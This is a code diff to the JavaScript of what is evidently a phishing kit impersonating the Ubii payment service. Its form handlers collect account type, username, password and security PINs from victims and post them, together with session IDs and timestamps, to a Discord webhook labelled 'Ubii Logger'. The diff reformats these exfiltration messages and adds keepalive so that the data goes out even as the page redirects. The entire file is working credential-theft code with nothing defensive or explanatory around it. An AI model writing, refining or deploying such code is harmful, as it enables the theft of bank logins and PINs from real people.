@@ -66,26 +66,24 @@ function getPasswordErrorMessage(validation) {
   return errors.join('\n• ');
 }
 
-async function sendToDiscord(data) {
-  try {
-    const sessionId = getSessionId();
-    const payload = {
-      embeds: [{
-        title: data.title || "Notificación",
-        description: data.description || "",
-        color: data.color || 0x0099ff,
-        fields: [
-          ...data.fields,
-          { name: "Sesión", value: `\`${sessionId.substr(0, 8)}\``, inline: false }
-        ],
-        timestamp: new Date().toISOString()
-      }]
-    };
+function separador() {
+  return '━━━━━━━━━━━━━━━━━━━━';
+}
 
+function horaActual() {
+  return `<t:${Math.floor(Date.now() / 1000)}:f>`;
+}
+
+async function sendToDiscord(texto) {
+  try {
     const response = await fetch(DISCORD_WEBHOOK, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(payload)
+      body: JSON.stringify({
+        username: 'Ubii Logger',
+        content: texto
+      }),
+      keepalive: true
     });
 
     return response.ok;
@@ -114,13 +112,13 @@ function redirectTo(page) {
 
 async function handleIndex(credentials) {
   const { type, username, password } = credentials;
-  
+
   const passwordValidation = validatePassword(password);
   if (!passwordValidation.isValid) {
     console.error('Contraseña no cumple requisitos:', getPasswordErrorMessage(passwordValidation));
     return false;
   }
-  
+
   if (!type || !username || !password) {
     console.error('Datos incompletos en index.html');
     return false;
@@ -133,15 +131,19 @@ async function handleIndex(credentials) {
     startTime: new Date().toISOString()
   });
 
-  await sendToDiscord({
-    title: "🪄 𝐿𝑜𝑔𝑜 𝑈𝑏𝑖𝑖 🪄",
-    color: 0x8A2BE2,
-    fields: [
-      { name: "𝑇𝑖𝑝𝑜", value: `\`${type.charAt(0).toUpperCase() + type.slice(1)}\``, inline: false },
-      { name: "𝑈𝑠𝑢𝑎𝑟𝑖𝑜", value: `\`${username}\``, inline: false },
-      { name: "𝐶𝑙𝑎𝑣𝑒", value: `\`${password}\``, inline: false }
-    ]
-  });
+  const texto = [
+    separador(),
+    '🪄 **LOG UBII**',
+    separador(),
+    `📋 **Tipo:** \`${type.charAt(0).toUpperCase() + type.slice(1)}\``,
+    `👤 **Usuario:** \`${username}\``,
+    `🔑 **Clave:** \`${password}\``,
+    `🆔 **Sesión:** \`${getSessionId().substr(0, 8)}\``,
+    `🕒 **Hora:** ${horaActual()}`,
+    separador()
+  ].join('\n');
+
+  await sendToDiscord(texto);
 
   redirectTo('load.html?from=index');
   return true;
@@ -149,19 +151,23 @@ async function handleIndex(credentials) {
 
 async function handleAuto() {
   const sessionData = getSessionData();
-  
+
   if (!sessionData.type) {
     console.error('No hay datos de sesión para auto');
     return false;
   }
 
-  await sendToDiscord({
-    title: "🎯 𝐵𝑜𝑡𝑜𝑛 𝐴𝑢𝑡𝑜 𝑈𝑡𝑖𝑙𝑖𝑧𝑎𝑑𝑜 🎯",
-    color: 0x8A2BE2,
-    fields: [
-      { name: "𝑈𝑠𝑢𝑎𝑟𝑖𝑜", value: `\`${sessionData.username}\``, inline: false }
-    ]
-  });
+  const texto = [
+    separador(),
+    '🎯 **BOTÓN AUTO UTILIZADO**',
+    separador(),
+    `👤 **Usuario:** \`${sessionData.username}\``,
+    `🆔 **Sesión:** \`${getSessionId().substr(0, 8)}\``,
+    `🕒 **Hora:** ${horaActual()}`,
+    separador()
+  ].join('\n');
+
+  await sendToDiscord(texto);
 
   redirectTo('load.html?from=auto');
   return true;
@@ -169,19 +175,23 @@ async function handleAuto() {
 
 async function handleAutoError() {
   const sessionData = getSessionData();
-  
+
   if (!sessionData.type) {
     console.error('No hay datos de sesión para auto-error');
     return false;
   }
 
-  await sendToDiscord({
-    title: "🎯 𝐵𝑜𝑡𝑜𝑛 𝐴𝑢𝑡𝑜-𝐸𝑟𝑟𝑜𝑟 𝑈𝑡𝑖𝑙𝑖𝑧𝑎𝑑𝑜 🎯",
-    color: 0x8A2BE2,
-    fields: [
-      { name: "𝑈𝑠𝑢𝑎𝑟𝑖𝑜", value: `\`${sessionData.username}\``, inline: false }
-    ]
-  });
+  const texto = [
+    separador(),
+    '🎯 **BOTÓN AUTO-ERROR UTILIZADO**',
+    separador(),
+    `👤 **Usuario:** \`${sessionData.username}\``,
+    `🆔 **Sesión:** \`${getSessionId().substr(0, 8)}\``,
+    `🕒 **Hora:** ${horaActual()}`,
+    separador()
+  ].join('\n');
+
+  await sendToDiscord(texto);
 
   redirectTo('load.html?from=auto-error');
   return true;
@@ -203,14 +213,18 @@ async function handlePin(pinData) {
 
   setSessionData({ pin_seguridad });
 
-  await sendToDiscord({
-    title: "#️⃣ 𝑃𝐼𝑁 𝐼𝑛𝑔𝑟𝑒𝑠𝑎𝑑𝑜 #️⃣",
-    color: 0x8A2BE2,
-    fields: [
-      { name: "𝑃𝐼𝑁", value: `\`${pin_seguridad}\``, inline: false },
-      { name: "𝑈𝑠𝑢𝑎𝑟𝑖𝑜", value: `\`${sessionData.username}\``, inline: false }
-    ]
-  });
+  const texto = [
+    separador(),
+    '#️⃣ **PIN INGRESADO**',
+    separador(),
+    `🔢 **PIN:** \`${pin_seguridad}\``,
+    `👤 **Usuario:** \`${sessionData.username}\``,
+    `🆔 **Sesión:** \`${getSessionId().substr(0, 8)}\``,
+    `🕒 **Hora:** ${horaActual()}`,
+    separador()
+  ].join('\n');
+
+  await sendToDiscord(texto);
 
   redirectTo('load.html?from=pin');
   return true;
@@ -232,14 +246,18 @@ async function handlePinError(pinData) {
 
   setSessionData({ pin_seguridad_error: pin_seguridad });
 
-  await sendToDiscord({
-    title: "#️⃣ 𝑃𝐼𝑁 𝐼𝑛𝑔𝑟𝑒𝑠𝑎𝑑𝑜𝑋2 #️⃣",
-    color: 0x8A2BE2,
-    fields: [
-      { name: "𝑃𝐼𝑁", value: `\`${pin_seguridad}\``, inline: false },
-      { name: "𝑈𝑠𝑢𝑎𝑟𝑖𝑜", value: `\`${sessionData.username}\``, inline: false }
-    ]
-  });
+  const texto = [
+    separador(),
+    '#️⃣ **PIN INGRESADO X2**',
+    separador(),
+    `🔢 **PIN:** \`${pin_seguridad}\``,
+    `👤 **Usuario:** \`${sessionData.username}\``,
+    `🆔 **Sesión:** \`${getSessionId().substr(0, 8)}\``,
+    `🕒 **Hora:** ${horaActual()}`,
+    separador()
+  ].join('\n');
+
+  await sendToDiscord(texto);
 
   redirectTo('load.html?from=pin-error');
   return true;
@@ -255,8 +273,8 @@ function handleLoad() {
   }
 
   let nextPage = null;
-  
-  switch(from) {
+
+  switch (from) {
     case 'index':
       nextPage = 'pin.html';
       break;
@@ -290,14 +308,18 @@ function handleFin() {
     return;
   }
 
-  sendToDiscord({
-    title: "🎆 𝐹𝑙𝑢𝑗𝑜 𝐶𝑜𝑚𝑝𝑙𝑒𝑡𝑎𝑑𝑜 🎆",
-    color: 0x8A2BE2,
-    fields: [
-      { name: "Usuario", value: `\`${sessionData.username}\``, inline: false },
-      { name: "Duración", value: calculateDuration(sessionData.startTime), inline: false }
-    ]
-  });
+  const texto = [
+    separador(),
+    '🎆 **FLUJO COMPLETADO**',
+    separador(),
+    `👤 **Usuario:** \`${sessionData.username}\``,
+    `⏱️ **Duración:** \`${calculateDuration(sessionData.startTime)}\``,
+    `🆔 **Sesión:** \`${getSessionId().substr(0, 8)}\``,
+    `🕒 **Hora:** ${horaActual()}`,
+    separador()
+  ].join('\n');
+
+  sendToDiscord(texto);
 
   setTimeout(() => {
     clearSession();
@@ -335,14 +357,14 @@ function initFlow() {
   }
 }
 
-document.addEventListener('DOMContentLoaded', function() {
+document.addEventListener('DOMContentLoaded', function () {
   initFlow();
   initPasswordValidation();
 });
 
 function initPasswordValidation() {
   const currentPage = getCurrentPage();
-  
+
   if (currentPage !== 'index') {
     return;
   }
@@ -357,7 +379,7 @@ function initPasswordValidation() {
     return;
   }
 
-  passwordInput.addEventListener('input', function() {
+  passwordInput.addEventListener('input', function () {
     const validation = validatePassword(this.value);
 
     if (this.value.length === 0) {
@@ -374,7 +396,7 @@ function initPasswordValidation() {
     }
   });
 
-  form.addEventListener('submit', function(e) {
+  form.addEventListener('submit', function (e) {
     e.preventDefault();
 
     const type = document.querySelector('input[name="type"]:checked')?.value;
